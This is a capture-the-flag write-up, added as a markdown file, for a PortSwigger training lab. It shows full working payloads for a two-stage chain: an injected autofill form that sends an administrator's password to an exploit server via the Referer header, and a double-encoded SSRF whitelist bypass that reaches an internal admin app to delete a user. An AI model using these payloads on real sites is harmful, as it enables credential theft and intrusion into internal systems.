@@ -1,0 +1,108 @@
+---
+title: "Day 12: Autofill credential theft and whitelisted SSRF pivot"
+description: "12 Days of Swigmas Day 12: a password-manager autofill form steals the administrator password via Referer, then a double-encoded fragment bypasses the stock API whitelist to delete jackfrost on an internal admin app."
+date: "2026-12-24"
+published: true
+---
+
+# Day 12: Autofill credential theft and whitelisted SSRF pivot
+
+[12 Days of Swigmas](https://portswigger.net/burp/swigmas)
+
+**Goal:** Delete the user `jackfrost`
+**Solved instance:** `0af900fe044adc378059da0700fc00d6.web-security-academy.net`
+**Login:** `wiener:mistletoe`
+
+## Outcome
+
+Solved with a two-stage chain:
+
+1. HTML injection in `/my-account?email=` plus the strict CSP was bypassed with a password-manager autofill form to capture the simulated administrator's credentials via the `Referer` header.
+2. Logged in as `administrator`, bypassed the `/product/stock` host whitelist with a double-encoded fragment (`%2523`), scanned the internal `192.168.0.0/24` subnet, found the admin webapp at `192.168.0.166:8080`, and requested `/admin/delete?username=jackfrost`.
+
+## 1. Stage 1: steal the administrator password via autofill
+
+`/my-account?email=` reflects the `email` parameter unescaped inside the existing change-email form:
+
+```html
+<form class="login-form" name="change-email-form" action="/my-account/change-email" method="POST">
+  <label>Email</label>
+  <input required type="email" name="email" value="INJECTION">
+  <input required type="hidden" name="csrf" value="...">
+  <button class='button' type='submit'> Update email </button>
+</form>
+```
+
+The CSP is:
+
+```text
+default-src 'none'; script-src 'self'; style-src 'self'; img-src 'self'; connect-src 'self'; form-action 'self'
+```
+
+The bypass is a form that impersonates the login form so Chrome's password manager autofills the victim's saved `administrator` credentials and submits them. The original form must be closed first, and the original `Update email` button must be swallowed so the injected submit button is the only one available. An unclosed `<template>` at the end does that.
+
+Stored on the exploit server and delivered to the victim:
+
+```html
+"><script>location="https://TARGET/my-account?email=PAYLOAD";</script>
+```
+
+where the URL-encoded `email` payload is:
+
+```html
+"></form><form><p><label>Username:</label><br><input name=username></p><p><label>Password:</label><br><input type=password name=password></p><textarea name="email">"><meta name="referrer" content="unsafe-url"><meta http-equiv="refresh" content="1;url=https://EXPLOIT/?stage2=c1"></textarea><input type=submit value=submit></form><template>
+```
+
+Why this shape worked:
+
+- `"></form>` closes the original `change-email-form` and breaks out of the input value.
+- The injected `<form>` has no `action`, so it submits by `GET` back to the current `/my-account` URL.
+- `username`, `password`, and `email` become query parameters.
+- The `email` value breaks out of the reflected input value on the resulting page, rendering `meta referrer=unsafe-url` and a `meta refresh`.
+- `meta referrer=unsafe-url` makes the browser send the full current URL as `Referer` when the meta refresh navigates to the exploit server.
+- The unclosed `<template>` absorbs the trailing hidden `csrf` input and the original `Update email` button, leaving only the injected submit button for autofill submission.
+
+The exploit-server access log captured the administrator credentials in the `Referer`:
+
+```text
+referer: https://TARGET/my-account?username=administrator&password=cloumto0icrln9nmheay&email=...
+```
+
+## 2. Stage 2: whitelist bypass and internal admin app
+
+After logging in as `administrator`, `/product/stock` accepts `stockApi` but enforces an exact host whitelist:
+
+```text
+http://stock.weliketoshop.net:8080/...   -> allowed
+http://127.0.0.1/admin                   -> 400 External stock check host must be stock.weliketoshop.net
+```
+
+Use the classic whitelist parser differential with a double-encoded fragment in the URL. In the raw HTTP form body the `stockApi` value contains `%2523`:
+
+```http
+stockApi=http://192.168.0.166:8080%2523@stock.weliketoshop.net/admin/delete?username=jackfrost
+```
+
+The stock checker's URL parser sees `stock.weliketoshop.net` as the host, but when the URL is decoded again before fetching, `%23` becomes `#`. Everything after `#` is a fragment, so the actual request goes to `192.168.0.166:8080` with path `/admin/delete?username=jackfrost`.
+
+### Finding the internal admin app
+
+The internal subnet scan found:
+
+- `192.168.0.1:8080`: stock service (`400 "Missing parameter"`)
+- `192.168.0.166:8080`: admin webapp (`404 "Not Found"` on unknown paths, `200` on `/admin`)
+
+Requesting the delete path through the SSRF proxy solved the lab:
+
+```http
+GET /admin/delete?username=jackfrost HTTP/1.1
+Host: 192.168.0.166:8080
+```
+
+The lab banner immediately changed to Solved.
+
+## Key troubleshooting notes
+
+- Use the correct encoding layers for the SSRF bypass. With Python `requests` form data, sending `%2523` in the value encodes it again to `%252523`; send raw form bytes or use `%23` in the dict value so the wire body carries `%2523`.
+- In Day 12 the admin webapp is on port `8080` in the `192.168.0.0/24` range, not on `localhost:80` and not in the target's local `/24`.
+- On the HTML injection form, the leading `"></form>` and the trailing unclosed `<template>` were the key differences from the earlier failed form variants.
